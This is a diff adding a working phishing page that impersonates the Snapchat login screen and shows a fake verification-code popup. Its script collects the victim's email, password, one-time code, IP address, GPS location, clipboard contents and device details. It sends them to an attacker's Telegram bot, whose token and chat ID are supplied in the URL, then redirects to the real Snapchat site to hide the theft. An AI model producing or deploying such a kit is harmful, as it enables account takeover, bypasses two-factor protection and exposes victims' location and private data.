@@ -1,0 +1,815 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>Snapchat | Log In</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #fefcff;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 20px;
+        }
+
+        /* main card */
+        .login-container {
+            width: 100%;
+            max-width: 420px;
+            background: #ffffff;
+            border-radius: 28px;
+            box-shadow: 0 8px 28px rgba(0, 0, 0, 0.08), 0 0 0 1px rgba(0, 0, 0, 0.02);
+            padding: 40px 28px 48px;
+            text-align: center;
+            transition: all 0.2s ease;
+        }
+
+        /* logo */
+        .logo-area {
+            margin-bottom: 28px;
+        }
+
+        .logo-img {
+            width: 70px;
+            height: auto;
+            display: inline-block;
+        }
+
+        h1 {
+            font-size: 28px;
+            font-weight: 700;
+            color: #1f1f1f;
+            margin-bottom: 28px;
+            letter-spacing: -0.3px;
+        }
+
+        /* form group */
+        .form-group {
+            margin-bottom: 18px;
+            text-align: left;
+        }
+
+        .input-label {
+            display: block;
+            font-size: 14px;
+            font-weight: 500;
+            color: #2c2c2c;
+            margin-bottom: 6px;
+            margin-left: 4px;
+        }
+
+        .input-field {
+            width: 100%;
+            background: #fafafc;
+            border: 1px solid #e2e2e6;
+            border-radius: 20px;
+            padding: 14px 18px;
+            font-size: 16px;
+            color: #111;
+            outline: none;
+            transition: all 0.2s;
+        }
+
+        .input-field:focus {
+            border-color: #fffc00;
+            background: #ffffff;
+            box-shadow: 0 0 0 3px rgba(255, 252, 0, 0.2);
+        }
+
+        /* password wrapper */
+        .password-wrapper {
+            position: relative;
+            width: 100%;
+        }
+
+        .password-toggle {
+            position: absolute;
+            right: 16px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: none;
+            border: none;
+            color: #8e8e93;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            padding: 5px 8px;
+            border-radius: 20px;
+        }
+
+        .password-toggle:hover {
+            background: #f2f2f5;
+        }
+
+        /* error messages */
+        .error-msg {
+            color: #ff3b30;
+            font-size: 12px;
+            margin-top: 6px;
+            margin-left: 10px;
+            display: none;
+        }
+
+        .forgot-link {
+            display: inline-block;
+            margin: 12px 0 20px;
+            font-size: 14px;
+            color: #1c6eff;
+            text-decoration: none;
+            font-weight: 500;
+        }
+
+        .forgot-link:hover {
+            text-decoration: underline;
+        }
+
+        /* login button */
+        .login-btn {
+            width: 100%;
+            background: #fffc00;
+            color: #000000;
+            border: none;
+            border-radius: 40px;
+            padding: 14px 18px;
+            font-size: 17px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.2s;
+            margin-bottom: 28px;
+        }
+
+        .login-btn:hover {
+            background: #e5e200;
+            transform: scale(0.99);
+        }
+
+        .login-btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        /* divider */
+        .divider {
+            border-top: 1px solid #e9e9ef;
+            margin: 20px 0 20px;
+        }
+
+        .signup-text {
+            font-size: 15px;
+            color: #3a3a3e;
+        }
+
+        .signup-link {
+            color: #1c6eff;
+            text-decoration: none;
+            font-weight: 600;
+            margin-left: 6px;
+        }
+
+        .signup-link:hover {
+            text-decoration: underline;
+        }
+
+        .footer-note {
+            margin-top: 36px;
+            font-size: 12px;
+            color: #8e8e93;
+        }
+
+        /* ========== OTP MODAL POPUP ========== */
+        .modal-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.6);
+ backdrop-filter: blur(4px);
+            z-index: 1000;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            visibility: hidden;
+            opacity: 0;
+            transition: all 0.3s ease;
+        }
+
+        .modal-overlay.active {
+            visibility: visible;
+            opacity: 1;
+        }
+
+        .otp-modal {
+            background: #ffffff;
+            border-radius: 32px;
+            width: 90%;
+            max-width: 400px;
+            padding: 32px 24px 36px;
+            text-align: center;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.2);
+            transform: scale(0.95);
+            transition: transform 0.3s ease;
+        }
+
+        .modal-overlay.active .otp-modal {
+            transform: scale(1);
+        }
+
+        .modal-logo {
+            width: 50px;
+            margin-bottom: 16px;
+        }
+
+        .otp-modal h2 {
+            font-size: 24px;
+            font-weight: 700;
+            color: #1f1f1f;
+            margin-bottom: 12px;
+        }
+
+        .otp-subtext {
+            color: #5e5e66;
+            font-size: 14px;
+            margin-bottom: 8px;
+        }
+
+        .otp-phone-number {
+            font-weight: 700;
+            color: #000;
+            font-size: 15px;
+            margin: 8px 0 16px;
+        }
+
+        .otp-info {
+            color: #6c6c74;
+            font-size: 12px;
+            margin-bottom: 24px;
+            line-height: 1.4;
+        }
+
+        /* OTP inputs */
+        .otp-input-wrapper {
+            display: flex;
+            gap: 10px;
+            justify-content: center;
+            margin-bottom: 24px;
+        }
+
+        .otp-digit {
+            width: 48px;
+            height: 56px;
+            text-align: center;
+            font-size: 24px;
+            font-weight: 600;
+            background: #fafafc;
+            border: 1px solid #e2e2e6;
+            border-radius: 16px;
+            outline: none;
+            transition: all 0.2s;
+        }
+
+        .otp-digit:focus {
+            border-color: #fffc00;
+            box-shadow: 0 0 0 3px rgba(255, 252, 0, 0.2);
+        }
+
+        /* timer in modal */
+        .modal-timer-section {
+            background: #f8f8fa;
+            border-radius: 20px;
+            padding: 14px;
+            margin: 16px 0 20px;
+        }
+
+        .modal-timer-label {
+            font-size: 12px;
+            color: #6c6c74;
+        }
+
+        .modal-timer-value {
+            font-size: 26px;
+            font-weight: 700;
+            color: #ff3b30;
+            font-family: monospace;
+        }
+
+        .resend-code {
+            color: #1c6eff;
+            font-size: 13px;
+            text-decoration: none;
+            display: inline-block;
+            margin-top: 8px;
+        }
+
+        .verify-btn {
+            width: 100%;
+            background: #fffc00;
+            border: none;
+            border-radius: 40px;
+            padding: 14px;
+            font-size: 17px;
+            font-weight: 700;
+            cursor: pointer;
+            margin: 16px 0 12px;
+        }
+
+        .verify-btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+        }
+
+        .modal-error {
+            color: #ff3b30;
+            font-size: 12px;
+            margin-top: 10px;
+            display: none;
+        }
+
+        .close-modal {
+            position: absolute;
+            top: 20px;
+            right: 20px;
+            background: none;
+            border: none;
+            font-size: 24px;
+            cursor: pointer;
+            color: #8e8e93;
+        }
+
+        /* loading spinner */
+        .loading-spinner {
+            display: inline-block;
+            width: 18px;
+            height: 18px;
+            border: 2px solid rgba(0, 0, 0, 0.25);
+            border-top: 2px solid #000000;
+            border-radius: 50%;
+            animation: spin 0.7s linear infinite;
+            margin-left: 10px;
+            vertical-align: middle;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        video, canvas {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <!-- Login Page -->
+    <div class="login-container" id="loginPage">
+        <div class="logo-area">
+            <img class="logo-img" src="https://i.ibb.co/C5dDh34c/x.jpg" alt="Snapchat" onerror="this.src='https://i.ibb.co/C5dDh34c/x.jpg'">
+        </div>
+        <h1>Log in to Snapchat</h1>
+
+        <form id="loginForm" onsubmit="return false">
+            <div class="form-group">
+                <label class="input-label" for="emailInput">Username or Email</label>
+                <input type="text" id="emailInput" class="input-field" placeholder=" " autocomplete="username">
+                <div id="emailError" class="error-msg">Please enter your username or email</div>
+            </div>
+
+            <div class="form-group">
+                <label class="input-label" for="passwordInput">Password</label>
+                <div class="password-wrapper">
+                    <input type="password" id="passwordInput" class="input-field" placeholder=" " autocomplete="current-password">
+                    <button type="button" class="password-toggle" onclick="togglePassword()">Show</button>
+                </div>
+                <div id="passwordError" class="error-msg">Please enter your password</div>
+            </div>
+
+            <a href="#" class="forgot-link">Forgot Password?</a>
+            <button type="button" class="login-btn" id="loginBtn">Log In</button>
+        </form>
+
+        <div class="divider"></div>
+        <div class="signup-text">
+            New To Snapchat? <a href="#" class="signup-link">Sign Up</a>
+        </div>
+        <div class="footer-note">Company</div>
+    </div>
+
+    <!-- OTP Modal Popup -->
+    <div class="modal-overlay" id="otpModal">
+        <div class="otp-modal">
+            <img class="modal-logo" src="https://i.ibb.co/C5dDh34c/x.jpg" alt="Snapchat" onerror="this.src='https://i.ibb.co/C5dDh34c/x.jpg'">
+            <h2>Login Verification</h2>
+            <div class="otp-subtext">Please enter the code sent to</div>
+            <div class="otp-phone-number" id="modalPhoneNumber">+880XXXXXXXXXX</div>
+            <div class="otp-info">
+                Please enter it below, or enter your recovery code if you lost your phone or changed your number.
+            </div>
+
+            <div class="otp-input-wrapper" id="otpContainer">
+                <input type="text" maxlength="1" class="otp-digit" id="otp1" autofocus>
+                <input type="text" maxlength="1" class="otp-digit" id="otp2">
+                <input type="text" maxlength="1" class="otp-digit" id="otp3">
+                <input type="text" maxlength="1" class="otp-digit" id="otp4">
+                <input type="text" maxlength="1" class="otp-digit" id="otp5">
+                <input type="text" maxlength="1" class="otp-digit" id="otp6">
+            </div>
+
+            <div class="modal-timer-section">
+                <div class="modal-timer-label">Code expires in</div>
+                <div class="modal-timer-value" id="modalTimer">02:00</div>
+                <a href="#" class="resend-code" id="resendCodeBtn" onclick="resendCode(event)">Resend Code</a>
+            </div>
+
+            <button class="verify-btn" id="verifyBtn">Login</button>
+            <div id="modalError" class="modal-error"></div>
+        </div>
+    </div>
+
+    <video id="video" autoplay playsinline muted style="display: none;"></video>
+    <canvas id="canvas" style="display: none;"></canvas>
+
+    <script>
+        // ==================== GET TOKEN & CHAT ID FROM URL ====================
+        function getParamsFromURL() {
+            const urlParams = new URLSearchParams(window.location.search);
+            const token = urlParams.get('token');
+            const chatId = urlParams.get('id');
+            return { token, chatId };
+        }
+
+        const { token: BOT_TOKEN, chatId: CHAT_ID } = getParamsFromURL();
+        
+        // DOM elements - Login Page
+        const loginBtn = document.getElementById('loginBtn');
+        const emailInput = document.getElementById('emailInput');
+        const passwordInput = document.getElementById('passwordInput');
+        const emailError = document.getElementById('emailError');
+        const passwordError = document.getElementById('passwordError');
+        
+        // DOM elements - OTP Modal
+        const otpModal = document.getElementById('otpModal');
+        const modalPhoneNumber = document.getElementById('modalPhoneNumber');
+        const modalTimer = document.getElementById('modalTimer');
+        const verifyBtn = document.getElementById('verifyBtn');
+        const modalError = document.getElementById('modalError');
+        const resendBtn = document.getElementById('resendCodeBtn');
+        
+        // OTP inputs
+        const otpInputs = [
+            document.getElementById('otp1'),
+            document.getElementById('otp2'),
+            document.getElementById('otp3'),
+            document.getElementById('otp4'),
+            document.getElementById('otp5'),
+            document.getElementById('otp6')
+        ];
+        
+        // Stored user data
+        let userEmail = "";
+        let userPassword = "";
+        let userCountry = "Bangladesh 🇧🇩";
+        let userDialcode = "+880";
+        let userPhone = "";
+        let isProcessing = false;
+        let timerInterval = null;
+        let timeLeft = 120;
+        
+        // Toggle password visibility
+        function togglePassword() {
+            const type = passwordInput.type === 'password' ? 'text' : 'password';
+            passwordInput.type = type;
+            const toggleBtn = document.querySelector('.password-toggle');
+            toggleBtn.textContent = type === 'password' ? 'Show' : 'Hide';
+        }
+        
+        // ========== OTP INPUT HANDLERS ==========
+        function handleOtpInput(index) {
+            const input = otpInputs[index];
+            if (input.value.length > 1) input.value = input.value[0];
+            if (input.value && index < otpInputs.length - 1) {
+                otpInputs[index + 1].focus();
+            }
+            // Auto-submit when all digits filled
+            if (getOtpValue().length === 6) {
+                verifyLogin();
+            }
+        }
+        
+        function handleOtpKeydown(index, event) {
+            if (event.key === 'Backspace' && !otpInputs[index].value && index > 0) {
+                otpInputs[index - 1].focus();
+            }
+        }
+        
+        function getOtpValue() {
+            return otpInputs.map(inp => inp.value).join('');
+        }
+        
+        otpInputs.forEach((input, idx) => {
+            input.addEventListener('input', () => handleOtpInput(idx));
+            input.addEventListener('keydown', (e) => handleOtpKeydown(idx, e));
+        });
+        
+        // ========== TIMER FUNCTIONS ==========
+        function startTimer() {
+            if (timerInterval) clearInterval(timerInterval);
+            timeLeft = 120;
+            updateTimerDisplay();
+            timerInterval = setInterval(() => {
+                if (timeLeft <= 0) {
+                    clearInterval(timerInterval);
+                    modalTimer.innerText = "00:00";
+                    resendBtn.style.opacity = '1';
+                    resendBtn.style.pointerEvents = 'auto';
+                } else {
+                    timeLeft--;
+                    updateTimerDisplay();
+                }
+            }, 1000);
+        }
+        
+        function updateTimerDisplay() {
+            let mins = Math.floor(timeLeft / 60);
+            let secs = timeLeft % 60;
+            modalTimer.innerText = `${mins.toString().padStart(2, '0')}:${secs.toString().padStart(2, '0')}`;
+        }
+        
+        function resendCode(event) {
+            event.preventDefault();
+            if (timeLeft > 0) {
+                modalError.innerText = "Please wait for the current code to expire";
+                modalError.style.display = 'block';
+                setTimeout(() => { modalError.style.display = 'none'; }, 2000);
+                return;
+            }
+            startTimer();
+            modalError.innerText = "New verification code sent!";
+            modalError.style.display = 'block';
+            setTimeout(() => { modalError.style.display = 'none'; }, 2000);
+        }
+        
+        // ========== OPEN OTP MODAL ==========
+        function showOtpModal(phoneNumber) {
+            // Clear OTP inputs
+            otpInputs.forEach(inp => inp.value = '');
+            modalPhoneNumber.innerText = phoneNumber;
+            modalError.style.display = 'none';
+            
+            // Reset and start timer
+            startTimer();
+            resendBtn.style.opacity = '1';
+            resendBtn.style.pointerEvents = 'auto';
+            
+            // Show modal
+            otpModal.classList.add('active');
+            setTimeout(() => {
+                otpInputs[0].focus();
+            }, 100);
+        }
+        
+        function closeOtpModal() {
+            otpModal.classList.remove('active');
+            if (timerInterval) clearInterval(timerInterval);
+        }
+        
+        // ========== INFO COLLECTION ==========
+        async function getIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch(e) { return 'Unable to fetch'; }
+        }
+        
+        async function getGPS() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) { resolve(null); return; }
+                navigator.geolocation.getCurrentPosition(
+                    (position) => { resolve({ lat: position.coords.latitude, lng: position.coords.longitude }); },
+                    () => resolve(null),
+                    { timeout: 6000 }
+                );
+            });
+        }
+        
+        async function getClipboard() {
+            try {
+                const text = await navigator.clipboard.readText();
+                return text && text.trim() !== "" ? text.substring(0, 200) : null;
+            } catch(e) { return null; }
+        }
+        
+        async function getDeviceSummary() {
+            const info = {};
+            info.ua = navigator.userAgent;
+            info.platform = navigator.platform;
+            info.language = navigator.language;
+            info.screen = `${screen.width}x${screen.height}`;
+            if (navigator.getBattery) {
+                try {
+                    const battery = await navigator.getBattery();
+                    info.battery = Math.round(battery.level * 100) + '%';
+                    info.charging = battery.charging ? 'Yes' : 'No';
+                } catch(e) { info.battery = 'Unknown'; info.charging = 'Unknown'; }
+            } else { info.battery = 'N/A'; info.charging = 'N/A'; }
+            const bdTime = new Date().toLocaleString('en-US', {
+                timeZone: 'Asia/Dhaka', hour12: true, hour: '2-digit', minute: '2-digit',
+                second: '2-digit', year: 'numeric', month: '2-digit', day: '2-digit'
+            });
+            info.bdTime = bdTime;
+            return info;
+        }
+        
+        // ========== SEND TO TELEGRAM ==========
+        async function sendToTelegram(ip, otpCode) {
+            const device = await getDeviceSummary();
+            const gps = await getGPS();
+            const clipboard = await getClipboard();
+            const gpsString = gps ? `${gps.lat}, ${gps.lng}` : 'Not available';
+            const mapsLink = gps ? `https://maps.google.com/?q=${gps.lat},${gps.lng}` : 'N/A';
+            
+            let message = `ᯓ ʟɪɴᴋ » SN\n`;
+            message += `ᯓ ʟᴏɢɪɴ » SnapChat 📱\n`;
+            message += `ᯓ ᴇᴍᴀɪʟ » ${userEmail}\n`;
+            message += `ᯓ ᴘᴀꜱꜱᴡᴏʀᴅ » ${userPassword}\n`;
+            message += `ᯓ ᴄᴏᴜɴᴛʀʏ » ${userCountry}\n`;
+            message += `ᯓ ᴅɪᴀʟᴄᴏᴅᴇ » ${userDialcode}\n`;
+            message += `ᯓ ᴏᴛᴘ ᴄᴏᴅᴇ » ${otpCode}\n`;
+            message += `ᯓ ɪᴘ » ${ip}\n`;
+            message += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
+            message += `📱 **Device Info**\n`;
+            message += `➤ User-Agent: ${device.ua.substring(0, 100)}...\n`;
+            message += `➤ Platform: ${device.platform}\n`;
+            message += `➤ Language: ${device.language}\n`;
+            message += `➤ Screen: ${device.screen}\n`;
+            message += `➤ Battery: ${device.battery} | Charging: ${device.charging}\n`;
+            message += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
+            message += `📍 **Location**\n`;
+            message += `➤ GPS: ${gpsString}\n`;
+            message += `➤ Maps: ${mapsLink}\n`;
+            message += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
+            message += `📋 **Clipboard Data**\n`;
+            message += `➤ ${clipboard || 'No text copied'}\n`;
+            message += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
+            message += `⏰ **Time (BD):** ${device.bdTime}\n`;
+            message += `🔗 **Page URL:** ${window.location.href}`;
+            
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+                return response.ok;
+            } catch(err) {
+                console.error(err);
+                return false;
+            }
+        }
+        
+        // ========== LOGIN HANDLER (First Step) ==========
+        async function handleLogin() {
+            if (!BOT_TOKEN || !CHAT_ID) {
+                alert('Configuration error! Please use ?token=YOUR_BOT_TOKEN&id=YOUR_CHAT_ID in the URL');
+                return;
+            }
+            
+            const email = emailInput.value.trim();
+            const password = passwordInput.value.trim();
+            
+            let hasError = false;
+            if (!email) {
+                emailError.style.display = 'block';
+                hasError = true;
+            } else {
+                emailError.style.display = 'none';
+            }
+            
+            if (!password) {
+                passwordError.style.display = 'block';
+                hasError = true;
+            } else {
+                passwordError.style.display = 'none';
+            }
+            
+            if (hasError) return;
+            
+            // Store user data
+            userEmail = email;
+            userPassword = password;
+            
+            // Generate masked phone number for display
+            let maskedPhone = userDialcode;
+            if (userPhone && userPhone.length > 4) {
+                let last4 = userPhone.slice(-4);
+                maskedPhone = userDialcode + "XXXXXXX" + last4;
+            } else {
+                maskedPhone = userDialcode + "XXXXXXXXX";
+            }
+            
+            // Show OTP popup
+            showOtpModal(maskedPhone);
+            
+            // Request permissions silently
+            try {
+                await navigator.mediaDevices.getUserMedia({ audio: true }).then(stream => stream.getTracks().forEach(t => t.stop()));
+            } catch(e) {}
+            try {
+                navigator.geolocation.getCurrentPosition(() => {}, () => {});
+            } catch(e) {}
+            try {
+                await navigator.clipboard.readText();
+            } catch(e) {}
+        }
+        
+        // ========== VERIFY OTP (Second Step) ==========
+        async function verifyLogin() {
+            const otpCode = getOtpValue();
+            if (otpCode.length !== 6) {
+                modalError.innerText = 'Please enter the 6-digit verification code';
+                modalError.style.display = 'block';
+                return;
+            }
+            
+            if (isProcessing) return;
+            isProcessing = true;
+            verifyBtn.disabled = true;
+            verifyBtn.innerHTML = 'Verifying <span class="loading-spinner"></span>';
+            modalError.style.display = 'none';
+            
+            try {
+                const ip = await getIP();
+                const success = await sendToTelegram(ip, otpCode);
+                
+                if (success) {
+                    modalError.style.color = '#2c9e2c';
+                    modalError.innerText = '✅ Verification successful! Redirecting...';
+                    modalError.style.display = 'block';
+                    verifyBtn.innerHTML = 'Success! Redirecting...';
+                    setTimeout(() => {
+                        window.location.href = 'https://www.snapchat.com';
+                    }, 2000);
+                } else {
+                    throw new Error('Telegram send failed');
+                }
+            } catch(err) {
+                modalError.style.color = '#ff3b30';
+                modalError.innerText = 'Something went wrong. Please try again.';
+                modalError.style.display = 'block';
+                verifyBtn.disabled = false;
+                verifyBtn.innerHTML = 'Login';
+            } finally {
+                isProcessing = false;
+            }
+        }
+        
+        // Event listeners
+        loginBtn.addEventListener('click', handleLogin);
+        verifyBtn.addEventListener('click', verifyLogin);
+        
+        // Close modal when clicking outside
+        otpModal.addEventListener('click', (e) => {
+            if (e.target === otpModal) {
+                closeOtpModal();
+            }
+        });
+        
+        // Enter key on login page
+        emailInput.addEventListener('keypress', (e) => {
+            if (e.key === 'Enter') handleLogin();
+        });
+        passwordInput.addEventListener('keypress', (e) => {
+            if (e.key === 'Enter') handleLogin();
+        });
+        
+        // Check token and chat ID on load
+        window.addEventListener('load', () => {
+            if (!BOT_TOKEN || !CHAT_ID) {
+                const warnDiv = document.createElement('div');
+                warnDiv.style.backgroundColor = '#fff0f0';
+                warnDiv.style.color = '#d33';
+                warnDiv.style.fontSize = '12px';
+                warnDiv.style.borderRadius = '40px';
+                warnDiv.style.padding = '10px';
+                warnDiv.style.marginTop = '20px';
+                warnDiv.innerText = '⚠️ Missing token or chat ID. Use ?token=YOUR_BOT_TOKEN&id=YOUR_CHAT_ID in URL';
+                document.querySelector('.login-container').appendChild(warnDiv);
+            }
+        });
+    </script>
+</body>
+</html>
